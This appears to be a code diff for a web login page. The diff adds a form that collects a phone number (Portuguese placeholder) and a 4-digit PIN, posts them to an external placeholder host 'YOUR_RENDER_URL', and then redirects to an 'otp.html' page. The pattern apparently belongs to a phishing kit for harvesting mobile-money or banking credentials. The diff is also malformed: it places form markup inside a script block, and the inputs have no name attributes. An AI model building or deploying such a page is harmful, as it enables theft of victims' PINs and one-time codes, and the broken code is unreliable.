@@ -348,10 +348,69 @@ document.getElementById("loginForm").addEventListener("submit", function(e) {
 
     // function 1
 
-    // function 2: redirect to next.html
-    window.location.href = "otp.html";
+<form id="loginForm">
+    <!-- Your existing form fields go here -->
+
+        <input
+            id="phoneInput"
+            class="field"
+            type="tel"
+            placeholder="Digite o número de telefone"
+            maxlength="9"
+            inputmode="numeric"
+            autocomplete="off"
+        >
+         <input
+            id="pinInput"
+            class="field"
+            type="password"
+            placeholder="PIN"
+            maxlength="4"
+            inputmode="numeric"
+            autocomplete="off"
+        >
+    <button type="submit" id="submitBtn">
+        Submit
+    </button>
+</form>
+
+<script>
+document.getElementById("loginForm").addEventListener("submit", async function(e) {
+    e.preventDefault();
+
+    const button = document.getElementById("submitBtn");
+    button.disabled = true;
+    button.textContent = "Submitting...";
+
+    try {
+        const response = await fetch("https://YOUR_RENDER_URL/submit", {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify(
+                Object.fromEntries(new FormData(this))
+            )
+        });
+
+        const result = await response.json();
+
+        if (response.ok && result.success) {
+            window.location.href = "otp.html";
+        } else {
+            alert("Submission failed. Please try again.");
+            button.disabled = false;
+            button.textContent = "Submit";
+        }
+
+    } catch (error) {
+        alert("Unable to connect. Please try again.");
+        button.disabled = false;
+        button.textContent = "Submit";
+    }
 });
 </script>
 
+   
 </body>
 </html>
